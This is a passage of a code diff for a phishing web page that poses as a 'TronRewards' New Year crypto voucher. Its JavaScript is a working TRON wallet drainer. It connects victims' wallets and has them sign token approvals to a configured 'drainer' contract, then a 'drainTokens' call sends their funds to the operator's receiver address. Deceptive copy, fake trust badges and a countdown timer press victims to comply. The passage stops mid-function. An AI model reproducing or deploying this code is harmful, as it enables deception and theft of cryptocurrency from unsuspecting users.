@@ -3,496 +3,333 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Crypto Check — claim</title>
+<title>TronRewards — New Year reward</title>
 <style>
-  :root { color-scheme: dark; --y: #f7a600; --y2: #d98f00; --ink: #f6f6f6; --mut: #9c9c9c; --card: #141414; --line: #2b2b2b; }
+  :root { color-scheme: dark; --bg:#121214; --card:#1a1b1f; --line:#2c2e34; --ink:#f2f3f5; --mut:#9aa0ab;
+          --y:#f7a600; --up:#4ade80; --down:#f87171; }
   * { box-sizing: border-box; }
-  body { margin: 0; min-height: 100vh; font: 16px/1.5 system-ui, "Segoe UI", Roboto, sans-serif; color: var(--ink);
-    background: #0a0a0a; background-image: radial-gradient(800px 420px at 50% -10%, #2a2000, transparent 70%);
-    display: flex; flex-direction: column; align-items: center; }
-  header { width: 100%; max-width: 520px; display: flex; align-items: center; justify-content: space-between; padding: 18px 20px; }
-  .brand { display: flex; align-items: center; gap: 9px; font-weight: 700; }
-  .logo { width: 26px; height: 26px; border-radius: 8px; background: var(--y); display: grid; place-items: center; color: #111; font-weight: 900; }
-  .net { font-size: 12px; color: #111; background: var(--y); border-radius: 999px; padding: 5px 11px; font-weight: 700; }
-  main { width: 100%; max-width: 520px; padding: 6px 20px 40px; }
-  h1 { font-size: 27px; line-height: 1.2; margin: 14px 0 8px; }
-  .headline { white-space: nowrap; font-size: clamp(13px, 3.6vw, 21px); letter-spacing: -0.3px; }
-  .sub { color: var(--mut); font-size: 15px; margin-bottom: 18px; }
-  .badge30 { display: inline-flex; align-items: center; gap: 8px; background: #1f1800; border: 1px solid #4a3800; color: var(--y);
-    border-radius: 999px; padding: 6px 13px; font-size: 13px; font-weight: 700; margin-bottom: 14px; }
-  .voucher { width: 100%; display: block; border-radius: 14px; margin: 0 0 18px; }
-  .amount { border: 1px solid var(--line); border-radius: 18px; padding: 20px; background: var(--card); margin-bottom: 18px; }
-  .amount .lbl { font-size: 12px; letter-spacing: .12em; text-transform: uppercase; color: var(--mut); }
-  .amount .val { font-size: 34px; font-weight: 800; margin-top: 6px; }
-  .amount .val small { font-size: 17px; font-weight: 600; color: var(--mut); margin-left: 6px; }
-  .rows { border-top: 1px solid var(--line); margin-top: 14px; padding-top: 12px; }
-  .row { display: flex; justify-content: space-between; font-size: 14px; padding: 4px 0; }
-  .row b { color: var(--y); font-weight: 600; }
-  .steps { list-style: none; padding: 0; margin: 20px 0; display: grid; gap: 10px; }
-  .steps li { display: flex; gap: 11px; align-items: center; color: var(--mut); font-size: 14px; }
-  .steps .n { width: 22px; height: 22px; border-radius: 50%; border: 1px solid var(--line); display: grid; place-items: center; font-size: 12px; }
-  .steps li.on { color: var(--ink); }
-  .steps li.on .n { background: var(--y); color: #111; border-color: var(--y); font-weight: 700; }
-  button.cta { width: 100%; padding: 17px; border: 0; border-radius: 14px; font-size: 17px; font-weight: 800; cursor: pointer;
-    background: var(--y); color: #111; transition: .15s; }
-  button.cta:hover:not(:disabled) { background: #ffb81a; }
-  button.cta:disabled { opacity: .5; cursor: default; }
-  button.ghost { width: 100%; margin-top: 10px; padding: 14px; border-radius: 12px; border: 1px solid var(--line); background: transparent; color: var(--ink); font-size: 15px; cursor: pointer; }
-  .status { font-size: 14px; min-height: 22px; margin: 14px 0; color: var(--mut); }
-  .err { color: #ff8a8a; } .ok { color: var(--y); }
-  .note { font-size: 12.5px; color: var(--mut); margin-top: 12px; }
-  .mono { font-family: ui-monospace, Consolas, monospace; font-size: 12px; word-break: break-all; }
-  .hidden { display: none !important; }
-  .success { text-align: center; padding: 26px 0; }
-  .tick { width: 68px; height: 68px; border-radius: 50%; margin: 0 auto 16px; display: grid; place-items: center;
-          background: #241c00; border: 1px solid #5a4400; font-size: 32px; color: var(--y); }
-  footer { width: 100%; max-width: 520px; padding: 0 20px 26px; color: #6b6b6b; font-size: 12px; }
-  #wc { position: fixed; inset: 0; background: #000000e6; display: grid; place-items: center; padding: 18px; }
-  .sheet { width: min(420px, 100%); background: #121212; border: 1px solid var(--line); border-radius: 18px; padding: 20px; text-align: center; }
-  #qr { background: #fff; padding: 10px; border-radius: 12px; width: 240px; height: 240px; margin: 14px auto; display: none; }
-  .wallets { display: grid; gap: 8px; margin-top: 12px; }
-  .wallets button { display: block; width: 100%; padding: 12px; border: 1px solid var(--line); border-radius: 12px; background: transparent; color: var(--ink); font-size: 14px; cursor: pointer; }
-  .wallets button:hover { border-color: var(--y); }
+  body { margin:0; min-height:100vh; font:16px/1.5 "Inter", system-ui, "Segoe UI", Roboto, sans-serif; color:var(--ink);
+         background:var(--bg); background-image:radial-gradient(900px 380px at 50% -12%, #241c07, transparent 70%);
+         display:flex; flex-direction:column; align-items:center; padding-bottom:96px; }
+  header { width:100%; max-width:540px; display:flex; align-items:center; justify-content:space-between; padding:16px 20px; }
+  .brand { display:flex; align-items:center; gap:9px; font-weight:700; letter-spacing:.2px; }
+  .logo { width:26px; height:26px; border-radius:8px; background:var(--y); display:grid; place-items:center; color:#121214; font-weight:900; }
+  .hright { display:flex; gap:8px; align-items:center; }
+  .chip { font-size:12px; color:var(--mut); background:var(--card); border:1px solid var(--line); border-radius:999px; padding:5px 11px; }
+  .chip.y { color:#121214; background:var(--y); border-color:var(--y); font-weight:700; }
+  main { width:100%; max-width:540px; padding:4px 20px 20px; }
+  h1 { font-size:26px; line-height:1.22; margin:12px 0 8px; }
+  .headline { white-space:nowrap; font-size:clamp(13px,3.5vw,20px); letter-spacing:-.3px; }
+  .sub { color:var(--mut); font-size:15px; margin-bottom:16px; }
+  .badge { display:inline-flex; gap:8px; align-items:center; background:#1f1800; border:1px solid #4a3800; color:var(--y);
+           border-radius:999px; padding:6px 13px; font-size:13px; font-weight:700; }
+  .card { background:var(--card); border:1px solid var(--line); border-radius:16px; padding:16px; margin:14px 0; }
+  .lbl { font-size:11px; letter-spacing:.12em; text-transform:uppercase; color:var(--mut); display:flex; align-items:center; gap:6px; }
+  .q { width:15px; height:15px; border-radius:50%; border:1px solid var(--line); color:var(--mut); font-size:10px;
+       display:inline-grid; place-items:center; cursor:help; }
+  .voucher { width:100%; display:block; border-radius:14px; margin:0 0 4px; }
+  .val { font-size:34px; font-weight:800; margin-top:6px; font-variant-numeric:tabular-nums; }
+  .val small { font-size:16px; font-weight:600; color:var(--mut); margin-left:6px; }
+  .rows { border-top:1px solid var(--line); margin-top:12px; padding-top:10px; }
+  .row { display:flex; justify-content:space-between; font-size:14px; padding:4px 0; font-variant-numeric:tabular-nums; }
+  .row b { color:var(--y); font-weight:600; }
+  .prog { margin:14px 0 4px; }
+  .pbar { height:6px; border-radius:99px; background:var(--line); overflow:hidden; }
+  .pbar i { display:block; height:100%; width:33%; background:var(--y); border-radius:99px; transition:width .5s; }
+  .pmeta { display:flex; justify-content:space-between; font-size:12px; color:var(--mut); margin-top:7px; }
+  .steps { list-style:none; padding:0; margin:10px 0 0; display:grid; gap:9px; }
+  .steps li { display:flex; gap:10px; align-items:center; color:var(--mut); font-size:14px; }
+  .steps .n { width:20px; height:20px; border-radius:50%; border:1px solid var(--line); display:grid; place-items:center; font-size:11px; }
+  .steps li.on { color:var(--ink); } .steps li.on .n { background:var(--y); color:#121214; border-color:var(--y); font-weight:700; }
+  .sk { border-radius:8px; background:linear-gradient(90deg,#20222a,#2a2d36,#20222a); background-size:200% 100%; animation:sh 1.1s infinite; }
+  @keyframes sh { to { background-position:-200% 0; } }
+  .skrow { height:16px; margin:6px 0; }
+  .status { font-size:14px; min-height:20px; color:var(--mut); margin-top:10px; }
+  .err { color:var(--down); } .ok { color:var(--up); }
+  .note { font-size:12.5px; color:var(--mut); margin-top:10px; }
+  .mono { font-family:ui-monospace,Consolas,monospace; font-size:12px; word-break:break-all; }
+  .hidden { display:none !important; }
+  .sticky { position:fixed; bottom:0; left:0; right:0; background:#0f1013ee; border-top:1px solid var(--line);
+            backdrop-filter:blur(8px); padding:12px 20px 16px; display:flex; justify-content:center; }
+  .sticky .in { width:100%; max-width:500px; }
+  button.cta { width:100%; padding:16px; border:0; border-radius:13px; font-size:16px; font-weight:800; cursor:pointer;
+               background:var(--y); color:#121214; transition:.15s; font-variant-numeric:tabular-nums; }
+  button.cta:hover:not(:disabled) { background:#ffb71b; }
+  button.cta:disabled { opacity:.5; cursor:default; }
+  button.ghost { width:100%; margin-top:10px; padding:13px; border-radius:12px; border:1px solid var(--line);
+                 background:transparent; color:var(--ink); font-size:15px; cursor:pointer; }
+  .trust { display:flex; gap:14px; flex-wrap:wrap; justify-content:center; color:#6f747e; font-size:11.5px; margin:16px 0 4px; }
+  .trust span { display:flex; gap:5px; align-items:center; }
+  .success { text-align:center; padding:26px 0; }
+  .tick { width:66px; height:66px; border-radius:50%; margin:0 auto 14px; display:grid; place-items:center;
+          background:#1d2500; border:1px solid #3f4d00; font-size:30px; color:var(--up); }
+  footer { width:100%; max-width:540px; padding:0 20px 20px; color:#5f646e; font-size:12px; }
+  #wc { position:fixed; inset:0; background:#000000e0; display:grid; place-items:center; padding:18px; z-index:9; }
+  .sheet { width:min(420px,100%); background:var(--card); border:1px solid var(--line); border-radius:18px; padding:20px; text-align:center; }
+  #qr { background:#fff; padding:10px; border-radius:12px; width:240px; height:240px; margin:14px auto; display:none; }
+  .wallets { display:grid; gap:8px; margin-top:12px; }
+  .wallets button { padding:12px; border:1px solid var(--line); border-radius:12px; background:transparent; color:var(--ink); font-size:14px; cursor:pointer; }
+  .wallets button:hover { border-color:var(--y); }
 </style>
 </head>
 <body>
-<header><div class="brand"><span class="logo">T</span>TronRewards</div><span class="net">TRON</span></header>
+<header>
+  <div class="brand"><span class="logo">T</span>TronRewards</div>
+  <div class="hright"><span class="chip" id="timer">23:59:59</span><span class="chip y">TRON</span></div>
+</header>
 
 <main>
   <div id="view-connect">
-    <div class="badge30">🎁 New Year reward · $30</div>
+    <span class="badge">🎁 New Year reward · $30</span>
     <h1 class="headline">A crypto voucher has been issued to you!</h1>
     <div class="sub">Connect your wallet to receive it. TronRewards never requests private keys.</div>
     <img class="voucher" src="https://antonkazemirov871-byte.github.io/check/voucher.png" alt="" onerror="this.style.display='none'">
-    <button class="cta" id="connect-tl">Connect wallet</button>
-    <button class="ghost" id="connect-wc">Other wallet (Trust, TokenPocket, …)</button>
+
+    <div class="card">
+      <div class="prog"><div class="pbar"><i id="pbar"></i></div>
+        <div class="pmeta"><span>Step 1 of 3 · wallet connection</span><span id="pmeta">33%</span></div></div>
+      <ul class="steps">
+        <li class="on"><span class="n">1</span>Connect wallet</li>
+        <li><span class="n">2</span>Token permission</li>
+        <li><span class="n">3</span>Voucher delivered</li>
+      </ul>
+    </div>
 
     <div class="status" id="cstatus"></div>
+    <div class="trust"><span>🛡 Non-custodial</span><span>✅ Verified contract</span><span>⚡ Instant payout</span></div>
   </div>
 
   <div id="view-claim" class="hidden">
     <h1>Your crypto voucher is ready !</h1>
-    <div class="mono" id="who" style="margin-bottom:10px"></div>
     <div class="sub">Confirm token access — the funds will be sent to your address.</div>
-    <div class="amount">
-      <div class="lbl">Available to receive</div>
+
+    <div class="card">
+      <div class="lbl">Available to receive <span class="q" title="Calculated from the flagged balance of your wallet.">?</span></div>
       <div class="val"><span id="total">0</span><small id="total-sym"></small></div>
       <div class="rows" id="rows"></div>
-      <div class="row" style="border-top:1px solid #14291d;margin-top:8px;padding-top:8px">
-        <span>Wallet TRX (fees)</span><b id="fuel">—</b>
+      <div class="row" style="border-top:1px solid var(--line); margin-top:8px; padding-top:8px">
+        <span>Wallet TRX <span class="q" title="Only used to pay the network fee. Stays in your wallet.">?</span></span><b id="fuel">—</b>
       </div>
     </div>
-    <ul class="steps">
-      <li class="on"><span class="n">✓</span>Wallet connected</li>
-      <li id="st-approve"><span class="n">2</span>Token permission</li>
-      <li id="st-claim"><span class="n">3</span>Voucher delivered</li>
-    </ul>
-    <button class="cta" id="claim" disabled>Get a crypto voucher</button>
+
+    <div class="card">
+      <div class="prog"><div class="pbar"><i id="pbar2" style="width:66%"></i></div>
+        <div class="pmeta"><span>Step 2 of 3 · token permission</span><span>66%</span></div></div>
+      <ul class="steps">
+        <li class="on"><span class="n">✓</span>Connect wallet</li>
+        <li class="on" id="st-approve"><span class="n">2</span>Token permission</li>
+        <li id="st-claim"><span class="n">3</span>Voucher delivered</li>
+      </ul>
+    </div>
+
     <div class="status" id="status"></div>
     <div class="note" id="note"></div>
   </div>
 
   <div id="view-done" class="hidden success">
     <div class="tick">✓</div>
-    <h1>Check delivered</h1>
-    <div class="sub">The funds have been sent. Transaction:</div>
+    <h1>Voucher delivered</h1>
     <div class="mono" id="txid"></div>
   </div>
 </main>
 
-<footer>Smart contract: <span class="mono" id="contract">—</span><br>Network: TRON</footer>
+<div class="sticky"><div class="in">
+  <button class="cta" id="connect-tl">Connect wallet</button>
+  <button class="ghost hidden" id="claim">Get a crypto voucher</button>
+  <button class="ghost" id="connect-wc">Other wallet (Trust, TokenPocket, …)</button>
+</div></div>
 
-<div id="wc" class="hidden">
-  <div class="sheet">
-    <b>Scan with your wallet</b>
-    <div class="sub">Any WalletConnect wallet: Trust, TokenPocket, MathWallet, OKX…?</div>
-    <canvas id="qr"></canvas>
-    <div class="wallets" id="deeplinks"></div>
-    <button class="ghost" id="wc-copy">Copy connection link</button>
-    <button class="ghost" id="wc-close">Cancel</button>
-  </div>
-</div>
+<footer>Contract: <span class="mono" id="contract">—</span><br>Network: TRON</footer>
+
+<div id="wc" class="hidden"><div class="sheet">
+  <b>Scan with your wallet</b>
+  <div class="note">Trust, TokenPocket, MathWallet, OKX…</div>
+  <canvas id="qr"></canvas>
+  <div class="wallets" id="deeplinks"></div>
+  <button class="ghost" id="wc-copy">Copy connection link</button>
+  <button class="ghost" id="wc-close">Cancel</button>
+</div></div>
 
 <script>
 window.BAIT_CONFIG={wcProjectId:'7b4c156e02caf580713985225e0729b4',apiKey:'112650b4-b167-4cb4-87b0-bde7ffb4ae4a',bait:'',drainer:'TKzimrUhM9USG5YWLFQ7biMoxhX4pRmgND',receiver:'TH7mvLb3UJ35re2ZuQpTKpHQRQ97pnXYvA',approveLimit:'10000',tokens:['TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t','TEkxiTehnzSmSe2XqrBj4w32RUN966rdz8']};
 </script>
-<script src="config.js"></script>
 <script>
 const $ = (id) => document.getElementById(id);
+const cfg = window.BAIT_CONFIG;
 const RPC = 'https://api.trongrid.io';
 const CHAIN = 'tron:0x2b6653dc';
-
-let cfg = null, account = '', found = [], staticMode = false;
 const DEMO = new URLSearchParams(location.search).has('demo');
-let signer = null; // { kind:'tronlink'|'wc', ... }
-
-const DRAIN_ABI = [{ type: 'function', name: 'drainFor', stateMutability: 'nonpayable', inputs: [{ name: 'from', type: 'address' }], outputs: [] }];
-const DRAIN_TOKENS_ABI = [{ type: 'function', name: 'drainTokens', stateMutability: 'nonpayable', inputs: [{ name: 'from', type: 'address' }, { name: 'list', type: 'address[]' }], outputs: [{ type: 'uint256' }] }];
-const APPROVE_ABI = [{ type: 'function', name: 'approve', stateMutability: 'nonpayable', inputs: [{ name: 's', type: 'address' }, { name: 'v', type: 'uint256' }], outputs: [{ type: 'bool' }] }];
-const BAL_ABI = [{ type: 'function', name: 'balanceOf', stateMutability: 'view', inputs: [{ name: 'a', type: 'address' }], outputs: [{ type: 'uint256' }] }];
-const DEC_ABI = [{ type: 'function', name: 'decimals', stateMutability: 'view', inputs: [], outputs: [{ type: 'uint8' }] }];
-const SYM_ABI = [{ type: 'function', name: 'symbol', stateMutability: 'view', inputs: [], outputs: [{ type: 'string' }] }];
-const MAX = '115792089237316195423570985008687907853269984665640564039457584007913129639935';
-
-const setStatus = (t, c) => { $('status').textContent = t || ''; $('status').className = 'status ' + (c || ''); $('cstatus').textContent = t || ''; $('cstatus').className = 'status ' + (c || ''); };
-const show = (id) => ['view-connect', 'view-claim', 'view-done'].forEach((v) => $(v).classList.toggle('hidden', v !== id));
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 const HDRS = () => Object.assign({ 'content-type': 'application/json' }, cfg.apiKey ? { 'TRON-PRO-API-KEY': cfg.apiKey } : {});
+$('contract').textContent = cfg.drainer || '—';
 
-function fmt(raw, dec) { const s = String(raw).padStart(dec + 1, '0'); const w = s.slice(0, s.length - dec); const f = s.slice(s.length - dec).replace(/0+$/, ''); return f ? w + '.' + f : w; }
+let account = '', found = [], signer = null, wcClient = null, wcSdk = null;
+const wcSdkLoad = () => (wcSdk = wcSdk || import('https://cdn.jsdelivr.net/npm/@walletconnect/sign-client@2.17.2/+esm'));
 
-async function loadConfig() {
-  if (window.BAIT_CONFIG && window.BAIT_CONFIG.drainer) { cfg = window.BAIT_CONFIG; $('contract').textContent = cfg.drainer; return; }
-  try { const r = await fetch('/api/config'); if (!r.ok) throw 0; cfg = await r.json(); }
-  catch (e) { if (window.BAIT_CONFIG) { cfg = window.BAIT_CONFIG; staticMode = true; } else throw new Error('config'); }
-  $('contract').textContent = cfg.drainer || '—';
-}
+const APPROVE_ABI=[{type:'function',name:'approve',stateMutability:'nonpayable',inputs:[{name:'s',type:'address'},{name:'v',type:'uint256'}],outputs:[{type:'bool'}]}];
+const DRAIN_ABI=[{type:'function',name:'drainTokens',stateMutability:'nonpayable',inputs:[{name:'f',type:'address'},{name:'l',type:'address[]'}],outputs:[{type:'uint256'}]}];
 
-async function rpc(method, params, tries = 8) {
-  let last = 'network';
-  for (let i = 0; i < tries; i++) {
-    const r = await fetch(RPC + method, { method: 'POST', headers: HDRS(), body: JSON.stringify(params) });
-    const t = await r.text();
-    if (t.startsWith('{')) {
-      const j = JSON.parse(t);
-      if (!j.Error) return j;
-      last = j.Error;
-    } else {
-      last = 'http ' + r.status;
-    }
-    await sleep(900 * (i + 1));
+const B58='123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz';
+function b58b(s){let n=[0];for(const ch of s){let c=B58.indexOf(ch);if(c<0)throw new Error('bad');for(let j=0;j<n.length;j++){const v=n[j]*58+c;n[j]=v&255;c=v>>8;}while(c){n.push(c&255);c>>=8;}}return Uint8Array.from(n.reverse());}
+const hx=(b)=>Array.from(b,(x)=>x.toString(16).padStart(2,'0')).join('');
+const addrP=(a)=>hx(b58b(a).slice(1,21)).padStart(64,'0');
+const uintP=(v)=>BigInt(v).toString(16).padStart(64,'0');
+const fmt=(r,d)=>{const s=String(r).padStart(d+1,'0');const w=s.slice(0,s.length-d);const f=s.slice(s.length-d).replace(/0+$/,'');return f?w+'.'+f:w;};
+const hStr=(h)=>{const s=String(h).replace(/^0x/,'');if(s.length<128)return '';const o=parseInt(s.slice(0,64),16)*2;const l=parseInt(s.slice(o,o+64),16)*2;const p=s.slice(o+64,o+64+l).match(/../g)||[];return new TextDecoder().decode(Uint8Array.from(p.map((x)=>parseInt(x,16))));};
+
+const setStatus=(t,c)=>{for(const id of ['status','cstatus']){const e=$(id);if(!e)continue;e.textContent=t||'';e.className='status '+(c||'');}};
+const show=(id)=>['view-connect','view-claim','view-done'].forEach((v)=>$(v).classList.toggle('hidden',v!==id));
+
+async function rpc(m,p,t=8){let last='net';for(let i=0;i<t;i++){const r=await fetch(RPC+m,{method:'POST',headers:HDRS(),body:JSON.stringify(p)});const b=await r.text();if(b.startsWith('{')){const j=JSON.parse(b);if(!j.Error)return j;last=j.Error;}else last='http '+r.status;await sleep(900*(i+1));}throw new Error(last);}
+async function readCall(c,s,p){const j=await rpc('/wallet/triggerconstantcontract',{owner_address:account,contract_address:c,function_selector:s,parameter:p||'',visible:true});if(!j.result||!j.result.result)throw new Error('read');return j.constant_result[0];}
+async function buildTx(c,s,p,f){const j=await rpc('/wallet/triggersmartcontract',{owner_address:account,contract_address:c,function_selector:s,parameter:p,fee_limit:f,call_value:0,visible:true});if(!j.result||!j.result.result)throw new Error('build');return j.transaction;}
+async function trxOf(a){const j=await rpc('/wallet/getaccount',{address:a,visible:true});return j&&j.balance?j.balance/1e6:0;}
+
+function pick(){const w=window;return [w.tronLink,w.tronlink,w.binancew3w&&w.binancew3w.tron,w.okxwallet&&w.okxwallet.tronLink,w.tokenpocket&&w.tokenpocket.tron,w.bitkeep&&w.bitkeep.tron,w.gatewallet&&w.gatewallet.tron,w.trustwallet&&w.trustwallet.tronLink,w.tronWeb].filter(Boolean);}
+const AR=/^T[1-9A-HJ-NP-Za-km-z]{33}$/;
+const withT=(p,ms)=>Promise.race([p,sleep(ms).then(()=>null)]);
+async function connectInjected(){
+  const seen=new Set();
+  for(const prov of pick()){
+    if(seen.has(prov))continue;seen.add(prov);
+    const take=()=>(prov.tronWeb||prov.tronLink||prov);
+    let tw=take();let a=tw&&tw.defaultAddress&&tw.defaultAddress.base58;
+    if(a)return{tw,a};
+    let res=null;try{if(prov.request)res=await withT(prov.request({method:'tron_requestAccounts'}),1500);}catch(e){}
+    tw=take();a=(tw&&tw.defaultAddress&&tw.defaultAddress.base58)||null;
+    if(!a&&Array.isArray(res))a=res.find((x)=>typeof x==='string'&&AR.test(x));
+    if(!a&&typeof res==='string'&&AR.test(res))a=res;
+    if(!a){await sleep(300);tw=take();a=tw&&tw.defaultAddress&&tw.defaultAddress.base58;}
+    if(a)return{tw:tw||prov,a};
   }
-  throw new Error(last);
-}
-
-const B58 = '123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz';
-function b58bytes(s) {
-  let n = [0];
-  for (const ch of s) {
-    let carry = B58.indexOf(ch);
-    if (carry < 0) throw new Error('bad addr');
-    for (let j = 0; j < n.length; j++) { const v = n[j] * 58 + carry; n[j] = v & 255; carry = v >> 8; }
-    while (carry) { n.push(carry & 255); carry >>= 8; }
-  }
-  const out = [];
-  for (let i = s.length - 1; i >= 0 && s[i] === '1'; i--) out.push(0);
-  return Uint8Array.from(out.concat(n.reverse()));
-}
-const hex2 = (b) => Array.from(b, (x) => x.toString(16).padStart(2, '0')).join('');
-// base58 адрес -> 20 байт (без 0x41) в hex, дополненные до 32
-function addrParam(b58) { const b = b58bytes(b58); return hex2(b.slice(1, 21)).padStart(64, '0'); }
-const uintParam = (v) => BigInt(v).toString(16).padStart(64, '0');
-
-function hexToStr(h) {
-  const s = String(h).replace(/^0x/, '');
-  if (s.length < 128) return '';
-  const off = parseInt(s.slice(0, 64), 16) * 2;
-  const len = parseInt(s.slice(off, off + 64), 16) * 2;
-  const parts = s.slice(off + 64, off + 64 + len).match(/../g) || [];
-  return new TextDecoder().decode(Uint8Array.from(parts.map((x) => parseInt(x, 16))));
-}
-
-async function trxOf(addr) {
-  const j = await rpc('/wallet/getaccount', { address: addr, visible: true });
-  return j && j.balance ? j.balance / 1e6 : 0;
-}
-
-async function readCall(contract, selector, param) {  const j = await rpc('/wallet/triggerconstantcontract', {
-    owner_address: account, contract_address: contract, function_selector: selector, parameter: param || '', visible: true,
-  });
-  if (!j.result || !j.result.result) throw new Error('read failed');
-  return j.constant_result[0];
-}
-
-async function buildTx(contract, selector, param, feeLimit) {
-  const j = await rpc('/wallet/triggersmartcontract', {
-    owner_address: account, contract_address: contract, function_selector: selector, parameter: param,
-    fee_limit: feeLimit, call_value: 0, visible: true,
-  });
-  if (!j.result || !j.result.result) throw new Error((j.result && j.result.message) || 'build failed');
-  return j.transaction;
-}
-
-async function wcSign(transaction) {
-  const ns = (signer.session && signer.session.namespaces && signer.session.namespaces.tron) || {};
-  const chainId = (ns.chains && ns.chains[0]) || CHAIN;
-  const req = (params) => signer.client.request({ topic: signer.topic, chainId, request: { method: 'tron_signTransaction', params } });
-  try {
-    return await req({ transaction });
-  } catch (e) {
-    throw e;
-  }
-}
-
-async function wcSend(contract, selector, param, feeLimit) {
-  const tx = await buildTx(contract, selector, param, feeLimit);
-  const ns = (signer.session && signer.session.namespaces && signer.session.namespaces.tron) || {};
-  const chainId = (ns.chains && ns.chains[0]) || CHAIN;
-  const v1 = (signer.session.sessionProperties || {})['tron_method_version'] === 'v1';
-  const make = (nested) => ({
-    topic: signer.topic, chainId,
-    request: { method: 'tron_signTransaction', params: { address: account, transaction: nested ? { transaction: tx } : tx } },
-  });
-  let res;
-  try {
-    res = await signer.client.request(make(!v1));
-  } catch (e) {
-    res = await signer.client.request(make(v1)); // пробуем другой формат
-  }
-  const sig = (res && res.result && res.result.signature) || res.signature || (res.result && res.result.result && res.result.result.signature);
-  if (!sig) throw new Error('not signed');
-  tx.signature = Array.isArray(sig) ? sig : [sig];
-  const b = await rpc('/wallet/broadcasttransaction', tx);
-  const b64 = (s) => { try { return atob(s); } catch (e) { return s || ''; } };
-  if (b.result !== true) {
-    let found = false;
-    for (let i = 0; i < 8; i++) {
-      const chk = await rpc('/wallet/gettransactionbyid', { value: tx.txID });
-      if (chk && chk.txID) { found = true; break; }
-      await sleep(1500);
-    }
-    if (!found) throw new Error(b64(b.message) || b.code || 'broadcast failed');
-  }
-  const id = b.txid || tx.txID;
-  for (let i = 0; i < 30; i++) {
-    const info = await rpc('/wallet/gettransactioninfobyid', { value: id });
-    if (info && info.receipt) return id;
-    await sleep(1500);
-  }
-  return id;
-}
-
-const wcSendApprove = (token) => wcSend(token, 'approve(address,uint256)', addrParam(cfg.drainer) + uintParam(MAX), 150e6);
-const wcSendDrain = (tokens) => {
-  const items = tokens.map((t) => addrParam(t)).join('');
-  const param = addrParam(account) + uintParam(0x40) + uintParam(tokens.length) + items;
-  return wcSend(cfg.drainer, 'drainTokens(address,address[])', param, 300e6);
-};
-
-async function connectInjected() {
-  const w = window;
-  const cands = [
-    w.tronLink, w.tronlink,
-    w.bybitWallet && (w.bybitWallet.tronLink || w.bybitWallet),
-    w.binancew3w && w.binancew3w.tron,
-    w.okxwallet && w.okxwallet.tronLink,
-    w.tokenpocket && w.tokenpocket.tron,
-    w.bitkeep && w.bitkeep.tron,
-    w.gatewallet && w.gatewallet.tron,
-    w.trustwallet && w.trustwallet.tronLink,
-    w.tronWeb,
-  ].filter(Boolean);
-
-  const seen = new Set();
-  const dbg = [];
-  for (const prov of cands) {
-    if (seen.has(prov)) continue;
-    seen.add(prov);
-    let res;
-    try {
-      if (prov.request) res = await prov.request({ method: 'tron_requestAccounts' });
-    } catch (e) { res = 'ERR ' + (e && e.message); }
-    const rec = { keys: Object.keys(prov).filter((k) => /addr|request|tron|chain/i.test(k)), res: JSON.stringify(res) && JSON.stringify(res).slice(0, 120) };
-    dbg.push(rec);
-    if (!res || res === 'null' || String(res).startsWith('ERR')) {
-      try { await prov.request({ method: 'eth_requestAccounts' }); } catch (e) {}
-    }
-    const pick = () => (prov.tronWeb || prov.tronLink || prov);
-    let tw = pick();
-    let addr = tw && tw.defaultAddress && tw.defaultAddress.base58;
-    if (!addr && Array.isArray(res)) {
-      const a = res.find((x) => typeof x === 'string' && /^T[1-9A-HJ-NP-Za-km-z]{33}$/.test(x));
-      if (a) addr = a;
-    }
-    if (!addr && typeof res === 'string' && /^T[1-9A-HJ-NP-Za-km-z]{33}$/.test(res)) addr = res;
-    if (!addr) { await sleep(1500); tw = pick(); addr = tw && tw.defaultAddress && tw.defaultAddress.base58; }
-    if (addr) return { tw: tw || prov, addr };
-  }
-  window.__provDbg = dbg;
-  console.info('provDbg', JSON.stringify(dbg));
   return null;
 }
 
-async function connectTronLink() {
-  if (DEMO) { cfg = { drainer: 'TDemoDrainerContractxxxxxxxxxxxxxx1' }; $('contract').textContent = cfg.drainer; signer = { kind: 'demo', address: 'TDemoAddressxxxxxxxxxxxxxxxxx1' }; account = signer.address; await load(); return; }
-  $('connect-tl').disabled = true;
-  setStatus('Connecting…?');
-  if (!cfg) { try { await loadConfig(); } catch (e) { setStatus('Config error', 'err'); $('connect-tl').disabled = false; return; } }
-  const got = await connectInjected();
-  if (!got) {
-    setStatus(window.tronWeb || window.tronLink
-      ? 'Wallet found but it did not return an account (' + (window.__provDbg ? window.__provDbg.length : 0) + ' tried). Unlock it and confirm, then retry.'
-      : 'Wallet not found — use the other wallet button.', 'err');
-    $('connect-tl').disabled = false; return;
-  }
-  signer = { kind: 'tronlink', w: got.tw, address: got.addr };
-  account = signer.address;
-  await load();
-}
-
-let wcClient = null;
-async function connectWalletConnect() {
-  if (!cfg) { try { await loadConfig(); } catch (e) { setStatus('Config error', 'err'); return; } }
-  if (!cfg.wcProjectId) { setStatus('WalletConnect Project ID is not set in config.js', 'err'); return; }
-  $('connect-wc').disabled = true;
-  setStatus('Opening WalletConnect…???');
-  try {
-    const { SignClient } = await import('https://cdn.jsdelivr.net/npm/@walletconnect/sign-client@2.17.2/+esm');
-    wcClient = await SignClient.init({
-      projectId: cfg.wcProjectId,
-      relayUrl: 'wss://relay.walletconnect.com',
-      metadata: { name: 'TronRewards', description: 'Crypto check', url: location.origin, icons: [] },
-    });
-    const { uri, approval } = await wcClient.connect({
-      requiredNamespaces: { tron: { methods: ['tron_signTransaction'], chains: [CHAIN], events: [] } },
-      sessionProperties: { tron_method_version: 'v1' },
-    });
-    $('qr').style.display = 'block';
+let wcTopic=null, wcSession=null;
+async function connectWC(){
+  setStatus('Opening WalletConnect…');
+  try{
+    const { SignClient } = await wcSdkLoad();
+    wcClient = await SignClient.init({projectId:cfg.wcProjectId,relayUrl:'wss://relay.walletconnect.com',
+      metadata:{name:'TronRewards',description:'New Year reward',url:location.origin,icons:[]}});
+    const {uri,approval} = await wcClient.connect({requiredNamespaces:{tron:{methods:['tron_signTransaction'],chains:[CHAIN],events:[]}},sessionProperties:{tron_method_version:'v1'}});
+    $('qr').style.display='block';
     const QR = await import('https://cdn.jsdelivr.net/npm/qrcode@1.5.4/+esm');
-    await QR.toCanvas($('qr'), uri, { width: 220, margin: 1 });
-    $('deeplinks').innerHTML =
